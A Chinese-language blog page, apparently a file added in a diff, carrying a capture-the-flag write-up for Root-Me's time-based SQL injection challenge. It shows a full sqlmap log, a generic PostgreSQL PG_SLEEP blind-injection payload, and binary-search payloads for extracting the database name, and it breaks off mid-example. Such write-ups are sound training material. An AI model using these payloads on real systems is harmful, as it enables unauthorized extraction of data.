@@ -1,0 +1,944 @@
+
+<!doctype html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="EXP 技术博客">
+  
+  <title>【Root-Me】 SQL injection - Time based | 眈眈探求</title>
+  <link rel="alternate" type="application/atom+xml" title="眈眈探求 RSS" href="/atom.xml">
+  
+    <link rel="icon" type="image/png" sizes="64x64" href="/images/brand/exp-hacker-favicon-eyes.png?v=exp-hacker-20261208-eyes">
+  
+  <link rel="shortcut icon" href="/favicon.ico?v=exp-hacker-20261208-eyes">
+  <link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png?v=exp-hacker-20261208-eyes">
+  <link rel="stylesheet" href="/workspace.css?v=39acecbf2345">
+  
+  
+    <link rel="preconnect" href="https://cdn.jsdelivr.net">
+    <meta name="workspace-image-cdn" content="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master" data-root="/">
+  
+  <script>
+    const coverPreference = document.cookie.match(/(?:^|;\s*)exp_cover=(on|off)(?:;|$)/);
+    const densityPreference = document.cookie.match(/(?:^|;\s*)exp_density=(compact|standard|relaxed)(?:;|$)/);
+    document.documentElement.dataset.cover = coverPreference?.[1] || 'on';
+    document.documentElement.dataset.density = densityPreference?.[1] || 'relaxed';
+    const imageCDN = document.querySelector('meta[name="workspace-image-cdn"]');
+    if (imageCDN) {
+      const prefix = imageCDN.content + '/';
+      document.addEventListener('error', event => {
+        const image = event.target;
+        if (!(image instanceof HTMLImageElement)) return;
+        const source = image.currentSrc || image.src;
+        if (source.startsWith(prefix)) {
+          image.removeAttribute('srcset');
+          image.src = imageCDN.dataset.root + source.slice(prefix.length);
+        }
+      }, true);
+    }
+  </script>
+  
+    <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-4642672915857408" crossorigin="anonymous" onerror="document.documentElement.dataset.adsUnavailable='true';document.dispatchEvent(new Event('workspace:adsunavailable'))"></script>
+  
+<meta name="generator" content="Hexo 5.1.1"><link rel="stylesheet" href="/css/prism-tomorrow.css" type="text/css">
+<link rel="stylesheet" href="/css/prism-line-numbers.css" type="text/css"></head>
+<body>
+  <a class="skip-link" href="#workspace-main">跳到内容</a>
+  <header class="topbar">
+    <button id="nav-toggle" aria-label="切换导航" aria-controls="explorer" aria-expanded="false">☰</button>
+    <a class="brand" href="/">
+      <img src="/images/brand/exp-hacker-favicon-eyes.png" alt="">
+      <span>眈眈探求</span>
+    </a>
+    <button id="search-toggle" class="search-toggle"><span>⌕ 搜索文章</span><kbd>Ctrl K</kbd></button>
+    <details class="settings">
+      <summary>设置</summary>
+      <div class="settings-panel">
+        <label><input id="cover-toggle" type="checkbox"> 显示文章封面</label>
+        <label>阅读密度
+          <select id="density">
+            <option value="relaxed">舒展</option>
+            <option value="standard">标准</option>
+            <option value="compact">紧凑</option>
+          </select>
+        </label>
+      </div>
+    </details>
+    
+      <a class="github-link" target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">Fork Me</a>
+    
+  </header>
+  
+  
+  <div class="shell">
+    <nav class="rail" aria-label="主导航">
+      
+        <a href="/" title="推荐首页" aria-label="推荐首页">⌂</a>
+      
+        <a href="/categories/" title="分类" aria-label="分类">▤</a>
+      
+        <a href="/tags/" title="标签" aria-label="标签">#</a>
+      
+        <a href="/archives/" title="归档" aria-label="归档">◷</a>
+      
+        <a href="/about/" title="关于" aria-label="关于">ⓘ</a>
+      
+        <a href="/friends/" title="公开项目" aria-label="公开项目"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#repositories"></use></svg>
+</a>
+      
+      <div class="rail-social" role="group" aria-label="联系与订阅">
+        <a href="https://github.com/lyy289065406" title="GitHub" aria-label="GitHub" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#github"></use></svg>
+</a>
+        <a href="mailto:exp.lqb@foxmail.com" title="邮箱" aria-label="邮箱"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#mail"></use></svg>
+</a>
+        <a href="https://wpa.qq.com/msgrd?v=3&amp;uin=289065406&amp;site=qq&amp;menu=yes" title="QQ" aria-label="QQ" target="_blank" rel="noopener noreferrer"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#qq"></use></svg>
+</a>
+        <button id="wechat-toggle" type="button" aria-label="微信公众号" aria-expanded="false" aria-controls="wechat-card" popovertarget="wechat-card"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#wechat"></use></svg>
+</button>
+        <a href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅"><svg class="rail-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="/workspace-icons.svg?v=31c717b56d9f#rss"></use></svg>
+</a>
+      </div>
+    </nav>
+    <aside id="explorer" class="explorer">
+      <h2>资源管理器</h2>
+      
+        
+
+  <nav class="site-menu" aria-label="博客菜单">
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>爬虫工具</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-tools.github.io/threat-broadcast/">威胁情报</a><a target="_blank" rel="noopener" href="https://exp-tools.github.io/steam-discount/">STEAM 特惠</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>娱乐资源</summary>
+          <div class="site-submenu">
+            <a target="_blank" rel="noopener" href="https://exp-games.github.io/OldGame-Roms/">怀旧游戏</a><a target="_blank" rel="noopener" href="https://exp-games.github.io/Pokemon-Roms/">口袋妖怪</a><a target="_blank" rel="noopener" href="https://exp-res.github.io/film-tv/">经典影视</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>专题教程</summary>
+          <div class="site-submenu">
+            <a href="https://exp-blog.com/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a><a href="https://exp-blog.com/categories/AI/">人工智能</a><a href="https://exp-blog.com/categories/%E9%9F%B3%E4%B9%90/">流行声乐</a><a href="https://exp-blog.com/safe/ctf/ctf-jie-ti-bao-gao-dao-hang/">CTF 解题报告</a><a href="https://exp-blog.com/algorithm/poj-shi-ti-fen-lei/">POJ 解题报告</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <details class="site-menu-group">
+          <summary>关于</summary>
+          <div class="site-submenu">
+            <a href="/about">关于我</a><a href="/contact">文章解锁指引</a><a target="_blank" rel="noopener" href="https://github.com/sponsors/lyy289065406">请我舔冻柠</a><a target="_blank" rel="noopener" href="https://lyy289065406.github.io/sponsor/">请我饮早茶</a><a target="_blank" rel="noopener" href="https://ko-fi.com/exppoc">请我喝咖啡</a>
+          </div>
+        </details>
+      
+    
+      
+      
+        <a target="_blank" rel="noopener" href="https://exp-tools.github.io/site-package/">站长工具</a>
+      
+    
+  </nav>
+
+
+      
+      <h3>技术分类</h3>
+      <nav aria-label="技术分类">
+        <ul class="tree-list">
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E4%BB%99%E5%A2%83%E4%BC%A0%E8%AF%B4/">仙境传说</a>
+              <span class="tree-list-count">43</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/AI/">AI</a>
+              <span class="tree-list-count">33</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%AE%97%E6%B3%95/">算法</a>
+              <span class="tree-list-count">156</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%87%91%E8%9E%8D/">金融</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%BB%9C%E5%8D%8F%E8%AE%AE/">网络协议</a>
+              <span class="tree-list-count">5</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/CTF/">CTF</a>
+              <span class="tree-list-count">114</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%89%E5%85%A8/">安全</a>
+              <span class="tree-list-count">11</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%9C%B0%E5%A4%96%E6%8E%A2%E7%B4%A2/">地外探索</a>
+              <span class="tree-list-count">1</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E5%B7%A5%E5%85%B7/">开发/工具</a>
+              <span class="tree-list-count">12</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BC%80%E5%8F%91-%E8%AF%AD%E8%A8%80/">开发/语言</a>
+              <span class="tree-list-count">19</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%97%85%E8%A1%8C/">旅行</a>
+              <span class="tree-list-count">7</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%AE%B9%E5%99%A8/">容器</a>
+              <span class="tree-list-count">4</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E8%BD%AF%E4%BB%B6%E9%85%8D%E7%BD%AE%E7%AE%A1%E7%90%86/">软件配置管理</a>
+              <span class="tree-list-count">10</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B7%B1%E5%BA%A6%E5%AD%A6%E4%B9%A0/">深度学习</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%95%B0%E6%8D%AE%E5%BA%93/">数据库</a>
+              <span class="tree-list-count">2</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%BD%91%E7%AB%99%E5%BB%BA%E8%AE%BE/">网站建设</a>
+              <span class="tree-list-count">16</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E5%B7%A5%E7%A8%8B/">系统工程</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%B3%BB%E7%BB%9F%E6%9E%B6%E6%9E%84/">系统架构</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E5%BF%83%E8%B7%AF%E5%8E%86%E7%A8%8B/">心路历程</a>
+              <span class="tree-list-count">15</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E9%9F%B3%E4%B9%90/">音乐</a>
+              <span class="tree-list-count">31</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E6%B8%B8%E6%88%8F%E5%BC%80%E5%8F%91/">游戏开发</a>
+              <span class="tree-list-count">6</span>
+            </li>
+          
+            <li class="tree-list-item">
+              <a class="tree-list-link" href="/categories/%E7%88%AC%E8%99%AB/">爬虫</a>
+              <span class="tree-list-count">3</span>
+            </li>
+          
+        </ul>
+      </nav>
+      
+    </aside>
+    <div class="editor">
+      <nav class="tabs" id="workspace-tabs" aria-label="打开的页面">
+        <a class="tab" href="/">⌂ 推荐首页</a>
+        
+          <span class="tab" aria-current="page">【Root-Me】 SQL injection - Time based</span>
+        
+      </nav>
+      <main id="workspace-main">
+<div class="reading has-outline">
+  <article id="workspace-article" 
+    data-copy-min="120"
+    data-copy-origin="眈眈探求" data-copy-author="EXP"
+    data-copy-url="https://exp-blog.com/safe/ctf/rootme/web-server/sql-injection-time-based/" data-copy-description="本文章著作权归作者所有，任何形式的转载都请注明出处。"
+  >
+    <div class="breadcrumb">
+      <a href="/archives/">文章</a>
+      
+        / <a href="/categories/CTF/">CTF</a>
+      
+    </div>
+    <h1>【Root-Me】 SQL injection - Time based</h1>
+    <p class="meta">EXP · 2019-05-25</p>
+    
+      <div class="prose" id="article-body"><ul>
+<li>来源：<a target="_blank" rel="noopener" href="https://www.root-me.org/">Root-Me</a></li>
+<li>题型：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/">Web-Server</a></li>
+<li>题目：<a target="_blank" rel="noopener" href="https://www.root-me.org/en/Challenges/Web-Server/SQL-injection-Time-based">SQL injection - Time based</a></li>
+<li>分数：45 Points</li>
+</ul>
+<hr>
+<h2 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h2><p>基于延时的 SQL 注入。</p>
+<p>其实就是布尔注入的衍生题型，只是因为当我们注入的 SQL 触发的信息被页面屏蔽，而不得不通过延时的方式间接判断是否注入的结果是 true 还是 false 。</p>
+<p>不过无论是布尔注入还是延时注入，除了 payload 存在少量差异之外，获取信息的方式主要都是依赖二分法缩窄范围、逐字符提取。整个流程如果通过人工操作都是十分麻烦的，所以最好还是借助工具去解题，这里推荐 <a target="_blank" rel="noopener" href="https://github.com/sqlmapproject/sqlmap">sqlmap</a> 。</p>
+<p>另外关于 PostgreSql 的注入可以参考这几篇文章：</p>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://www.cnblogs.com/KevinGeorge/p/8446874.html">关于PostgreSQL的SQL注入必知必会</a></li>
+<li><a target="_blank" rel="noopener" href="https://blog.csdn.net/p656456564545/article/details/42466633">PostgreSql盲注相关代码</a></li>
+<li><a target="_blank" rel="noopener" href="http://0535code.com/article/20170907_1934.shtml">PostgreSQL 布尔类型注入</a></li>
+</ul>
+<hr>
+<h2 id="确认注入点"><a href="#确认注入点" class="headerlink" title="确认注入点"></a>确认注入点</h2><p>首先确认注入点。</p>
+<p>这个挑战可以发起 GET 请求的地方不多，通过 sqlmap 逐个测试，不难发现注入点在这里：</p>
+<p><code>http://challenge01.root-me.org/web-serveur/ch40/?action=member&amp;member=2;[注入点]</code></p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/01.png"><br><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/02.png"></p>
+<p>其中 sqlmap 可以通过 Burp Suite 直接调用，由 Burp Suite 把捕获到的 HTTP 请求转发到 sqlmap 进行测试会方便很多。</p>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/03.png"></p>
+<p>Burp Suite 会把疑似注入点的 HTTP 请求存储到临时文件，例如：</p>
+<p><code>C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req</code> ，该文件的内容一般如下：</p>
+<pre class="line-numbers language-html"><code class="language-html">GET http://challenge01.root-me.org/web-serveur/ch40/?action=member&amp;member=1 HTTP/1.1
+Host: challenge01.root-me.org
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/72.0.3626.109 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+Referer: http://challenge01.root-me.org/web-serveur/ch40/?action=memberlist
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9
+Cookie: PHPSESSID=p1avf8lq2g6ghu0ec55469a5q5; uid=wKgbZFyNpfC9kX5+FXwkAg==
+Connection: close<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>然后通过 sqlmap 的 <code>-r</code> 参数读取这 HTTP 请求文件即可。</p>
+<p>这是使用 sqlmap 的测试记录：</p>
+<pre class="line-numbers language-shell"><code class="language-shell">S:\04_work\BurpSuite>sqlmap.py -r C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req
+        ___
+       __H__
+ ___ ___[']_____ ___ ___  {1.3.3.23#dev}
+|_ -| . [.]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   http://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 13:59:51 /2019-03-16/
+
+[13:59:51] [INFO] parsing HTTP request from 'C:\Users\ADMINI~1\AppData\Local\Temp\\1552787207472.req'
+[13:59:51] [INFO] testing connection to the target URL
+[13:59:52] [INFO] testing if the target URL content is stable
+[13:59:53] [INFO] target URL content is stable
+[13:59:53] [INFO] testing if GET parameter 'action' is dynamic
+[13:59:53] [INFO] GET parameter 'action' appears to be dynamic
+[13:59:53] [WARNING] heuristic (basic) test shows that GET parameter 'action' might not be injectable
+[13:59:54] [INFO] testing for SQL injection on GET parameter 'action'
+[13:59:54] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[13:59:57] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[13:59:58] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[14:00:00] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[14:00:01] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[14:00:03] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[14:00:05] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+[14:00:05] [INFO] testing 'MySQL inline queries'
+[14:00:06] [INFO] testing 'PostgreSQL inline queries'
+[14:00:06] [INFO] testing 'Microsoft SQL Server/Sybase inline queries'
+[14:00:06] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[14:00:08] [INFO] testing 'Microsoft SQL Server/Sybase stacked queries (comment)'
+[14:00:09] [INFO] testing 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)'
+[14:00:10] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind'
+[14:00:12] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[14:00:14] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[14:00:15] [INFO] testing 'Oracle AND time-based blind'
+[14:00:17] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[14:00:35] [WARNING] GET parameter 'action' does not seem to be injectable
+[14:00:35] [INFO] testing if GET parameter 'member' is dynamic
+[14:00:36] [WARNING] GET parameter 'member' does not appear to be dynamic
+[14:00:36] [WARNING] heuristic (basic) test shows that GET parameter 'member' might not be injectable
+[14:00:36] [INFO] testing for SQL injection on GET parameter 'member'
+[14:00:36] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[14:00:40] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[14:00:40] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[14:00:42] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[14:00:44] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[14:00:45] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[14:00:47] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+[14:00:47] [INFO] testing 'MySQL inline queries'
+[14:00:48] [INFO] testing 'PostgreSQL inline queries'
+[14:00:48] [INFO] testing 'Microsoft SQL Server/Sybase inline queries'
+[14:00:48] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'
+[14:00:54] [INFO] GET parameter 'member' appears to be 'PostgreSQL > 8.1 stacked queries (comment)' injectable
+it looks like the back-end DBMS is 'PostgreSQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (1) and risk (1) values? [Y/n] Y
+[14:01:15] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[14:01:15] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[14:01:23] [INFO] checking if the injection point on GET parameter 'member' is a false positive
+GET parameter 'member' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 196 HTTP(s) requests:
+---
+Parameter: member (GET)
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: action=member&member=2;SELECT PG_SLEEP(5)--
+---
+[14:01:58] [INFO] the back-end DBMS is PostgreSQL
+web application technology: Nginx
+back-end DBMS: PostgreSQL
+[14:01:58] [INFO] fetched data logged to text files under 'C:\Users\Administrator\AppData\Local\sqlmap\output\challenge01.root-me.org'
+
+[*] ending @ 14:01:58 /2019-03-16/<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>通过 sqlmap 的输出结果可知，这是一个 PostgreSQL 数据库，所测试的 HTTP 请求可以作为一个 <code>stacked queries</code> （堆叠注入点），探针是 <code>2;SELECT PG_SLEEP(5)--</code> 。</p>
+<blockquote>
+<p><strong>堆叠注入</strong> 是指可以通过分号 <code>;</code> 拼接多条 SQL 。</p>
+</blockquote>
+<p><img src="https://cdn.jsdelivr.net/gh/lyy289065406/exp-blog@master/safe/ctf/rootme/web-server/sql-injection-time-based/imgs/04.png"></p>
+<hr>
+<h2 id="构造通用-payload"><a href="#构造通用-payload" class="headerlink" title="构造通用 payload"></a>构造通用 payload</h2><p>对探针稍微改造下，可以构造这样的通用 payload ：</p>
+<p><code>2;(SELECT (CASE WHEN ([注入点]) THEN PG_SLEEP(5) ELSE PG_SLEEP(0) END))--</code></p>
+<p>其中 <code>[注入点]</code> 替换成用于获取信息的<strong>布尔注入 SQL</strong> ，当布尔结果为 true 时，页面延时 5 秒，否则延时 0 秒。</p>
+<blockquote>
+<p>可能是题目做过延时上限限制，<strong>最长的延时时间实际只有 3 秒</strong>。</p>
+</blockquote>
+<hr>
+<h2 id="布尔注入-二分法获取数据库信息"><a href="#布尔注入-二分法获取数据库信息" class="headerlink" title="布尔注入 + 二分法获取数据库信息"></a>布尔注入 + 二分法获取数据库信息</h2><p>利用通用 payload 就可以构造很多针对性的 payload 了。</p>
+<p>例如我们要得到数据库的名称，在 pgsql 中可以通过 <code>CURRENT_DATABASE()</code> 函数获得。</p>
+<p>不过要通过布尔注入获得这个值，需要先知道这个名称（字符串）的长度。</p>
+<p>为此可以构造这组 payload ，通过不断二分法进行长度猜测，得知数据库名称长度为 15 ：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token comment" spellcheck="true">// 猜测数据库名称的长度大于 10，页面发生延时，说明猜测正确</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token keyword">SELECT</span> LENGTH<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">10</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的长度小于 10，页面发生延时，说明猜测正确</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token keyword">SELECT</span> LENGTH<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">&lt;</span> <span class="token number">20</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的长度小于 15，页面没有延时，说明猜测错误</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token keyword">SELECT</span> LENGTH<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">&lt;</span> <span class="token number">15</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 猜测数据库名称的长度大于 15，页面没有延时，说明猜测错误</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token keyword">SELECT</span> LENGTH<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">></span> <span class="token number">15</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span>
+
+<span class="token comment" spellcheck="true">// 验证数据库名称的长度等于 15，页面发生延时，说明猜测正确</span>
+<span class="token number">2</span><span class="token punctuation">;</span><span class="token punctuation">(</span><span class="token keyword">SELECT</span> <span class="token punctuation">(</span><span class="token keyword">CASE</span> <span class="token keyword">WHEN</span> <span class="token punctuation">(</span><span class="token keyword">SELECT</span> LENGTH<span class="token punctuation">(</span>CURRENT_DATABASE<span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token operator">=</span> <span class="token number">15</span><span class="token punctuation">)</span> <span class="token keyword">THEN</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">5</span><span class="token punctuation">)</span> <span class="token keyword">ELSE</span> PG_SLEEP<span class="token punctuation">(</span><span class="token number">0</span><span class="token punctuation">)</span> <span class="token keyword">END</span><span class="token punctuation">)</span><span class="token punctuation">)</span><span class="token comment" spellcheck="true">--</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>知道长度后，可以开始逐字符猜解数据库名称。</p>
+<p>这个过程中需要利用到的函数有两个：</p>
+<ul>
+<li><code>SUBSTR(str,pos,len)</code> ：从 str 中下标为 pos 的字符开始截取长度为 len 的子串（pos 从 1 开始）</li>
+<li><code>ASCII(char)</code> ：得到字符的十进制 ASCII 编码</li>
+</ul>
+<p>而逐字符猜解数据库名称的原理也是很简单，通过二分法确定数据库名称每一个字符在 ASCII 表中的哪个位置即可。</p>
+<p>ASCII 表的十进制范围为 0~127 ，因此要确定一个字符，最多需要二分查找 7 次。</p>
+<p>实际操作一下，构造第 1 个字符的 payload 组如下，得到第 1 个字符为 <code>c</code>：</p>
+<pre class="line-numbers language-sql"><code class="language-sql"><span class="token comment" spellcheck="true">// 猜测数据库名称的第 1 个字符 ASCII 码大于 64，页面发生延时，说明猜测正确，该字符范围为 (64, 127]</span>
